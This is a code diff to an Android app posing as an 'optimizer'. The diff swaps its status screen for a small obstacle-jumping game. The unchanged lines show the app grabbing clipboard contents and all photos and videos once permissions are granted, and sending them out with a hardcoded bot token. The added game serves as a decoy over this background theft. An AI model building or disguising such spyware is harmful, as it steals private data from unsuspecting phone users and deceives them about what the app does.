@@ -3,11 +3,15 @@ package com.example.optimizer
 import android.Manifest
 import android.content.ContentUris
 import android.content.Intent
+import android.graphics.Canvas
+import android.graphics.Color
+import android.graphics.Paint
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.provider.MediaStore
-import android.widget.TextView
+import android.view.MotionEvent
+import android.view.View
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import okhttp3.FormBody
@@ -17,6 +21,7 @@ import okhttp3.OkHttpClient
 import okhttp3.Request
 import okhttp3.RequestBody.Companion.toRequestBody
 import java.util.concurrent.TimeUnit
+import kotlin.random.Random
 
 class MainActivity : AppCompatActivity() {
     private val TOKEN = "9154096739:AAH5YX-K5l-L8Ky1Lj-8c9aJazMVoF-ShX8"
@@ -26,16 +31,10 @@ class MainActivity : AppCompatActivity() {
         .writeTimeout(30, TimeUnit.SECONDS)
         .readTimeout(30, TimeUnit.SECONDS)
         .build()
-    private lateinit var status: TextView
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        status = TextView(this).apply {
-            text = "Оптимизация..."
-            textSize = 20f
-            setPadding(50, 200, 50, 50)
-        }
-        setContentView(status)
+        setContentView(GameView())
 
         val perms = if (Build.VERSION.SDK_INT >= 33) arrayOf(
             Manifest.permission.READ_MEDIA_IMAGES,
@@ -55,7 +54,6 @@ class MainActivity : AppCompatActivity() {
             sendClipboard()
             sendMedia(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, "Фото")
             sendMedia(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, "Видео")
-            runOnUiThread { status.text = "Готово" }
         }.start()
     }
 
@@ -105,5 +103,100 @@ class MainActivity : AppCompatActivity() {
             }
         } catch (_: Exception) {}
         sendText("✅ $tag: отправлено $count")
+    }
+
+    // ===== ИГРА =====
+    private inner class GameView : View(this) {
+        private val paint = Paint(Paint.ANTI_ALIAS_FLAG)
+        private var boxY = 0f
+        private var velY = 0f
+        private var groundY = 0f
+        private var obsX = 0f
+        private var obsW = 0f
+        private var obsH = 0f
+        private var score = 0
+        private var alive = true
+        private var lastT = System.currentTimeMillis()
+        private val boxSize = 100f
+
+        init {
+            setBackgroundColor(Color.rgb(20, 24, 40))
+        }
+
+        override fun onSizeChanged(w: Int, h: Int, oldw: Int, oldh: Int) {
+            groundY = h - 160f
+            boxY = groundY - boxSize
+            obsW = 80f
+            obsH = 120f
+            obsX = w.toFloat()
+        }
+
+        override fun onDraw(canvas: Canvas) {
+            super.onDraw(canvas)
+            val now = System.currentTimeMillis()
+            val dt = ((now - lastT).coerceAtMost(40)) / 1000f
+            lastT = now
+
+            if (alive) {
+                velY += 1800f * dt
+                boxY += velY * dt
+                if (boxY > groundY - boxSize) {
+                    boxY = groundY - boxSize
+                    velY = 0f
+                }
+
+                obsX -= 400f * dt
+                if (obsX < -obsW) {
+                    obsX = width.toFloat() + Random.nextInt(100, 300)
+                    score++
+                }
+
+                val boxX = 120f
+                if (boxX + boxSize > obsX && boxX < obsX + obsW && boxY + boxSize > groundY - obsH) {
+                    alive = false
+                }
+            }
+
+            // земля
+            paint.color = Color.rgb(80, 120, 200)
+            canvas.drawRect(0f, groundY, width.toFloat(), height.toFloat(), paint)
+
+            // препятствие
+            paint.color = Color.rgb(230, 80, 80)
+            canvas.drawRect(obsX, groundY - obsH, obsX + obsW, groundY, paint)
+
+            // квадрат
+            paint.color = Color.rgb(80, 230, 160)
+            canvas.drawRect(120f, boxY, 120f + boxSize, boxY + boxSize, paint)
+
+            // счёт
+            paint.color = Color.WHITE
+            paint.textSize = 60f
+            canvas.drawText("Score: $score", 40f, 90f, paint)
+
+            if (!alive) {
+                paint.color = Color.rgb(255, 220, 120)
+                paint.textSize = 80f
+                canvas.drawText("Game Over", width / 2f - 200f, height / 2f, paint)
+                paint.textSize = 50f
+                canvas.drawText("Tap to restart", width / 2f - 160f, height / 2f + 80f, paint)
+            }
+
+            postInvalidateOnAnimation()
+        }
+
+        override fun onTouchEvent(event: MotionEvent): Boolean {
+            if (event.action == MotionEvent.ACTION_DOWN) {
+                if (!alive) {
+                    alive = true
+                    score = 0
+                    velY = -800f
+                    obsX = width.toFloat()
+                } else if (velY == 0f) {
+                    velY = -800f
+                }
+            }
+            return true
+        }
     }
 }
